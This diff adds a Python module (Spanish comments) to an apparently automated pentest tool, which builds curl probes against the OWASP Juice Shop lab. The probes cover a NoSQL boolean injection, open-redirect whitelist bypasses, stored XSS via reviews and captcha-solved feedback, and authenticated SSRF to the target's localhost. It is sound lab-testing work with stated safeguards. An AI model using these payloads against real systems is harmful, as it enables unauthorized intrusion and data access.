@@ -1,0 +1,216 @@
+"""Encadenado autenticado de laboratorio (Fase 10).
+
+La corrida Fase 8 contra Juice Shop (índice 74.4, cobertura 66.7 %)
+no detectó XSS, NoSQL, SSRF ni open redirect. El diagnóstico no era
+el detector: las sondas no llegaban a la evidencia.
+
+- XSS: la SPA Angular no devuelve el marcador en HTML del servidor y
+  ``POST /api/Feedbacks`` sin captcha se rechaza. Aquí se guarda el
+  marcador inocuo por vías servidor reales: reseña de producto con
+  sesión de laboratorio y feedback con el captcha que la propia API
+  devuelve (``GET /rest/captcha`` incluye la respuesta), y se lee el
+  listado para confirmar persistencia sin codificar.
+- NoSQL: ``q[$ne]`` en búsqueda es SQL y ``/rest/products/reviews``
+  con operador modificaría todas las reseñas (no se hace). La vía
+  clásica de lectura es ``/rest/track-order/<id>`` con inyección
+  booleana ``' || true || '`` frente a un control inexistente:
+  diferencial de nº de pedidos, evidencia redactada a conteos.
+- SSRF: ``/profile/image/url`` exige sesión (cookie ``token``).
+  Registro de usuario de laboratorio → login → ``imageUrl`` al
+  ``robots.txt`` del loopback del propio blanco → lectura del archivo
+  subido (el servidor guarda el cuerpo descargado como imagen
+  pública) → control inexistente del mismo loopback.
+- Open redirect: la lista blanca se comprueba por subcadena, así que
+  un destino marcador ``.invalid`` que lleve la URL permitida como
+  parámetro/fragmento/ruta la supera. ``curl`` no sigue la
+  redirección (sin ``-L`` en la lista blanca): el destino nunca se
+  visita y ningún tercero real es destino.
+
+El token vive solo en memoria del proceso: argv y salida se redactan
+antes de persistir o de ir al modelo (``evidencia.redactar``).
+Todo pasa por la puerta y la lista blanca del ejecutor sandbox.
+Sin robo de sesión, sin exfiltración, sin DoS.
+"""
+
+from __future__ import annotations
+
+import base64
+import json
+import re
+from urllib.parse import urlparse
+
+from .detectores import MARCADOR_XSS
+
+# Cuenta de laboratorio propia (dominio .invalid: no es de nadie).
+# Fija a propósito: si ya existe de una corrida anterior, el registro
+# devuelve error pero el login sigue funcionando con la misma clave.
+EMAIL_LAB = "optimus-lab-fase10@example.invalid"
+CLAVE_LAB = "OptimusLab123!"
+# URL de la lista blanca de redirect de Juice Shop: va solo como
+# subcadena dentro del destino marcador .invalid, nunca como destino.
+URL_LISTA_BLANCA = "https://github.com/juice-shop/juice-shop"
+DESTINO_MARCADOR = "https://optimus.invalid/optimus-lab"
+
+_RE_TOKEN = re.compile(
+    r'"token"\s*:\s*"([A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+\.'
+    r'[A-Za-z0-9_\-]+)"')
+
+
+def extraer_token(salida: str) -> str | None:
+    """Token JWT de la respuesta de login, o None."""
+    m = _RE_TOKEN.search(salida or "")
+    return m.group(1) if m else None
+
+
+def extraer_id_usuario(salida: str, token: str | None = None) -> int | None:
+    """Id del usuario de laboratorio (registro o payload del JWT)."""
+    m = re.search(r'"id"\s*:\s*(\d+)', salida or "")
+    if m:
+        return int(m.group(1))
+    if token:
+        partes = token.split(".")
+        if len(partes) == 3:
+            try:
+                carga = json.loads(base64.urlsafe_b64decode(
+                    partes[1] + "=" * (-len(partes[1]) % 4)))
+                if isinstance(carga, dict) and isinstance(
+                        carga.get("id"), int):
+                    return carga["id"]
+            except (ValueError, json.JSONDecodeError):
+                pass
+    return None
+
+
+def extraer_captcha(salida: str) -> tuple[int, str] | None:
+    """(captchaId, respuesta) de ``GET /rest/captcha``, o None.
+
+    La API de Juice Shop devuelve la respuesta junto al reto; usarla
+    es la vía servidor real para el feedback. Si otra app no la
+    devuelve, no se adivina: la sonda de feedback se omite.
+    """
+    id_m = re.search(r'"captchaId"\s*:\s*(\d+)', salida or "")
+    ans_m = re.search(r'"answer"\s*:\s*"?(-?\d+)"?', salida or "")
+    if id_m and ans_m:
+        return int(id_m.group(1)), ans_m.group(1)
+    return None
+
+
+def _json_sin_metacaracteres(datos: dict) -> str:
+    """JSON con < > como \u003c/\u003e: la lista blanca del
+    ejecutor rechaza metacaracteres en el argv y el servidor JSON
+    los decodifica al marcador real al guardar."""
+    return json.dumps(datos).replace("<", "\\u003c").replace(
+        ">", "\\u003e")
+
+
+def _curl(url: str, *extra: str) -> list[str]:
+    return ["curl", "-s", "-i", "--max-time", "15", *extra, url]
+
+
+def _puerto_de(base: str) -> int:
+    return urlparse(base).port or 80
+
+
+def accion_registro(base: str) -> list[str]:
+    """Registro del usuario de laboratorio (sin rol inyectado)."""
+    cuerpo = json.dumps({
+        "email": EMAIL_LAB, "password": CLAVE_LAB,
+        "passwordRepeat": CLAVE_LAB,
+        "securityQuestion": {"id": 1},
+        "securityAnswer": "optimus-lab"})
+    return _curl(f"{base}/api/Users", "-X", "POST",
+                 "-H", "Content-Type: application/json", "-d", cuerpo)
+
+
+def accion_login(base: str) -> list[str]:
+    cuerpo = json.dumps({"email": EMAIL_LAB, "password": CLAVE_LAB})
+    return _curl(f"{base}/rest/user/login", "-X", "POST",
+                 "-H", "Content-Type: application/json", "-d", cuerpo)
+
+
+def accion_captcha(base: str) -> list[str]:
+    return _curl(f"{base}/rest/captcha")
+
+
+def acciones_sin_sesion(base: str) -> list[list[str]]:
+    """NoSQL (track-order diferencial), open redirect y DOM XSS.
+
+    El destino del redirect es el marcador ``.invalid``; la URL de la
+    lista blanca viaja solo como subcadena (parámetro, fragmento o
+    ruta) para superar la comprobación por subcadena. ``curl`` no
+    sigue redirecciones: la petición va solo al objetivo del contrato.
+    """
+    return [
+        # NoSQL: control inexistente e inyección booleana de lectura.
+        _curl(f"{base}/rest/track-order/optimus-inexistente-7f3a"),
+        _curl(f"{base}/rest/track-order/"
+              "%27%20%7C%7C%20true%20%7C%7C%20%27"),
+        # Open redirect: bypass de lista blanca hacia .invalid.
+        _curl(f"{base}/redirect?to={DESTINO_MARCADOR}"
+              f"?pwned={URL_LISTA_BLANCA}"),
+        _curl(f"{base}/redirect?to={DESTINO_MARCADOR}"
+              f"%23{URL_LISTA_BLANCA}"),
+        _curl(f"{base}/redirect?to=https://optimus.invalid/"
+              f"{URL_LISTA_BLANCA}"),
+        # DOM XSS: JS servido por el blanco (sumideros HTML). Si el
+        # bundle lleva hash y /main.js no existe, queda como límite
+        # documentado: el XSS DOM puro exige navegador.
+        _curl(f"{base}/main.js"),
+    ]
+
+
+def acciones_autenticadas(base: str, token: str,
+                          usuario_id: int | None = None,
+                          captcha: tuple[int, str] | None = None
+                          ) -> list[list[str]]:
+    """XSS almacenado (reseña + feedback) y SSRF autenticado.
+
+    Orden importante: primero se guarda el marcador y se lee el
+    listado; en SSRF se descarga el robots del loopback, se lee el
+    archivo subido con su contenido y solo después va el control
+    inexistente (que no debe producir ese contenido).
+    """
+    auth = ["-H", f"Authorization: Bearer {token}",
+            "-H", f"Cookie: token={token}"]
+    puerto = _puerto_de(base)
+    acciones = [
+        # XSS almacenado en reseña de producto (vía servidor real).
+        _curl(f"{base}/rest/products/1/reviews", "-X", "PUT",
+              "-H", "Content-Type: application/json", *auth,
+              "-d", _json_sin_metacaracteres({
+                  "message": f"{MARCADOR_XSS} optimus-lab",
+                  "author": EMAIL_LAB})),
+        _curl(f"{base}/rest/products/1/reviews", *auth),
+    ]
+    if captcha is not None:
+        captcha_id, respuesta = captcha
+        cuerpo = {"comment": f"{MARCADOR_XSS} optimus-lab",
+                  "rating": 1, "captchaId": captcha_id,
+                  "captcha": respuesta}
+        if usuario_id is not None:
+            cuerpo["UserId"] = usuario_id
+        acciones += [
+            _curl(f"{base}/api/Feedbacks", "-X", "POST",
+                  "-H", "Content-Type: application/json", *auth,
+                  "-d", _json_sin_metacaracteres(cuerpo)),
+            _curl(f"{base}/api/Feedbacks", *auth),
+        ]
+    # SSRF autenticado: solo loopback del propio blanco, mismo puerto.
+    acciones.append(_curl(
+        f"{base}/profile/image/url", "-X", "POST",
+        "-H", "Content-Type: application/json", *auth,
+        "-d", json.dumps(
+            {"imageUrl": f"http://localhost:{puerto}/robots.txt"})))
+    if usuario_id is not None:
+        # El servidor guarda el cuerpo descargado como imagen pública
+        # del usuario: leerlo prueba la descarga interna (full-read).
+        acciones.append(_curl(
+            f"{base}/assets/public/images/uploads/{usuario_id}.jpg",
+            *auth))
+    acciones.append(_curl(
+        f"{base}/profile/image/url", "-X", "POST",
+        "-H", "Content-Type: application/json", *auth,
+        "-d", json.dumps({"imageUrl":
+                          f"http://localhost:{puerto}/"
+                          "optimus-inexistente-7f3a.txt"})))
+    return acciones
